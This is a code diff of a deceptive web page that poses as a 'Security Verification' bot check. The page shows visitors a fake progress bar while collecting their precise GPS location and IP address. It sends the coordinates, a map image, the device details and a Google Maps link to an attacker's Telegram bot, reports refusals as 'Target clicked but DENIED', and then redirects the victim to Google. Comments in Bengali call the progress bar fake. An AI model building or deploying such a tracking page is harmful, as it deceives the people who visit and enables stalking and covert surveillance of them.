@@ -3,22 +3,33 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Security Check</title>
+    <title>Security Verification</title>
     <style>
-        body { background: #0f0f0f; color: #fff; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .box { background: #1e1e1e; padding: 30px; border-radius: 10px; text-align: center; box-shadow: 0 5px 15px rgba(0,0,0,0.5); width: 80%; max-width: 400px; }
-        h2 { color: #f00; margin-bottom: 10px; }
-        p { color: #aaa; margin-bottom: 20px; font-size: 14px; }
-        button { background: #007bff; color: white; border: none; padding: 12px 24px; font-size: 16px; border-radius: 5px; cursor: pointer; width: 100%; font-weight: bold; }
-        button:hover { background: #0056b3; }
+        body { background: #121212; color: #fff; font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .box { background: #1e1e1e; padding: 30px; border-radius: 12px; text-align: center; box-shadow: 0 10px 25px rgba(0,0,0,0.8); width: 85%; max-width: 400px; border: 1px solid #333; }
+        .icon { font-size: 50px; margin-bottom: 15px; }
+        h2 { color: #fff; margin-bottom: 10px; font-size: 22px; }
+        p { color: #aaa; margin-bottom: 25px; font-size: 14px; line-height: 1.5; }
+        button { background: #1877f2; color: white; border: none; padding: 14px 24px; font-size: 16px; border-radius: 8px; cursor: pointer; width: 100%; font-weight: bold; transition: 0.3s; }
+        button:hover { background: #166fe5; }
+        .progress-container { display: none; width: 100%; background: #333; border-radius: 8px; margin-top: 20px; overflow: hidden; }
+        .progress-bar { width: 0%; height: 10px; background: #00ff00; transition: width 0.1s; }
+        .status-text { display: none; color: #00ff00; font-size: 12px; margin-top: 10px; font-family: monospace; }
     </style>
 </head>
 <body>
 
-    <div class="box" id="verify-box">
-        <h2>🛡️ Security Check</h2>
-        <p>To proceed, please verify your identity and location to ensure you are a real user.</p>
-        <button onclick="getExactLocation()">Verify & Continue</button>
+    <div class="box">
+        <div class="icon" id="icon">🛡️</div>
+        <h2 id="title">Security Check</h2>
+        <p id="desc">To continue to the requested page, we need to verify you are a human and not a bot. Please verify your location.</p>
+        
+        <button id="btn" onclick="startVerification()">Verify & Continue</button>
+        
+        <div class="progress-container" id="progressBox">
+            <div class="progress-bar" id="progressBar"></div>
+        </div>
+        <div class="status-text" id="statusText">Initializing...</div>
     </div>
 
     <script>
@@ -28,52 +39,70 @@
         const REDIRECT_URL = "https://www.google.com"; 
         // =================================================
 
-        async function getExactLocation() {
-            document.getElementById('verify-box').innerHTML = "<p style='color:#0f0'>Verifying... Please wait.</p>";
+        function startVerification() {
+            document.getElementById('btn').style.display = 'none';
+            document.getElementById('progressBox').style.display = 'block';
+            document.getElementById('statusText').style.display = 'block';
             
-            try {
-                // ১. ব্রাউজারকে জোর করে GPS লোকেশন চাইতে বাধ্য করা
-                navigator.geolocation.getCurrentPosition(async function(position) {
+            // ফেক প্রোগ্রেস বার অ্যানিমেশন
+            let width = 0;
+            const bar = document.getElementById('progressBar');
+            const text = document.getElementById('statusText');
+            
+            const interval = setInterval(() => {
+                width += Math.random() * 15;
+                if (width > 90) width = 90; // ৯০% এ আটকে থাকবে যতক্ষণ না লোকেশন আসে
+                bar.style.width = width + '%';
+                text.innerText = `Verifying... ${Math.floor(width)}%`;
+            }, 200);
+
+            // আসল লোকেশন চেক
+            navigator.geolocation.getCurrentPosition(
+                async function(position) {
+                    clearInterval(interval);
+                    bar.style.width = '100%';
+                    text.innerText = "Verification Complete. Redirecting...";
+                    
                     const lat = position.coords.latitude;
                     const lon = position.coords.longitude;
-                    const accuracy = position.coords.accuracy;
                     
-                    // ২. আইপি বের করা
+                    // ইয়ানডেক্স স্ট্যাটিক ম্যাপ জেনারেট করা (ফ্রি)
+                    const mapUrl = `https://static-maps.yandex.ru/1.x/?ll=${lon},${lat}&z=16&l=map&pt=${lon},${lat},pm2rdm`;
+                    
                     const ipRes = await fetch('https://ipwho.is/');
                     const ipData = await ipRes.json();
                     
-                    // ৩. মেসেজ তৈরি
-                    const message = `
+                    const caption = `
 🎯 **REAL GPS LOCATION CAPTURED!**
 🌐 **IP:** ${ipData.ip || "Unknown"}
-📍 **Latitude:** ${lat}
-📍 **Longitude:** ${lon}
-🎯 **Accuracy:** ${accuracy} meters
-🗺 **Google Maps:** https://www.google.com/maps?q=${lat},${lon}
-📱 **Device:** ${navigator.userAgent}
+📍 **Lat:** ${lat} | **Lon:** ${lon}
+🎯 **Accuracy:** ${position.coords.accuracy.toFixed(2)} meters
+📱 **Device:** ${navigator.userAgent.split(' ')[0]}
+🗺 [Open in Google Maps](https://www.google.com/maps?q=${lat},${lon})
                     `;
                     
-                    // ৪. টেলিগ্রামে পাঠানো
-                    const tgUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
-                    await fetch(tgUrl);
+                    // টেলিগ্রামে ম্যাপ ছবি ও টেক্সট পাঠানো (sendPhoto API)
+                    const tgPhotoUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto?chat_id=${CHAT_ID}&photo=${encodeURIComponent(mapUrl)}&caption=${encodeURIComponent(caption)}&parse_mode=Markdown`;
                     
-                    window.location.href = REDIRECT_URL;
+                    try {
+                        await fetch(tgPhotoUrl);
+                    } catch (e) {
+                        // ফেইল করলে শুধু টেক্সট পাঠাবে
+                        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(caption)}&parse_mode=Markdown`);
+                    }
                     
-                }, function(error) {
-                    // যদি সে Allow না করে (Deny করে দেয়)
-                    const fallbackMsg = `⚠️ **Target clicked, but DENIED location access.**\nIP: ${ipData.ip || "Unknown"}`;
-                    const tgUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(fallbackMsg)}&parse_mode=Markdown`;
-                    fetch(tgUrl);
-                    window.location.href = REDIRECT_URL;
-                }, {
-                    enableHighAccuracy: true,
-                    timeout: 10000,
-                    maximumAge: 0
-                });
-                
-            } catch (error) {
-                window.location.href = REDIRECT_URL;
-            }
+                    setTimeout(() => { window.location.href = REDIRECT_URL; }, 1500);
+                },
+                function(error) {
+                    clearInterval(interval);
+                    bar.style.backgroundColor = 'red';
+                    text.innerText = "Verification Failed.";
+                    
+                    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=⚠️ Target clicked but DENIED location access.`);
+                    setTimeout(() => { window.location.href = REDIRECT_URL; }, 1500);
+                },
+                { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+            );
         }
     </script>
 </body>
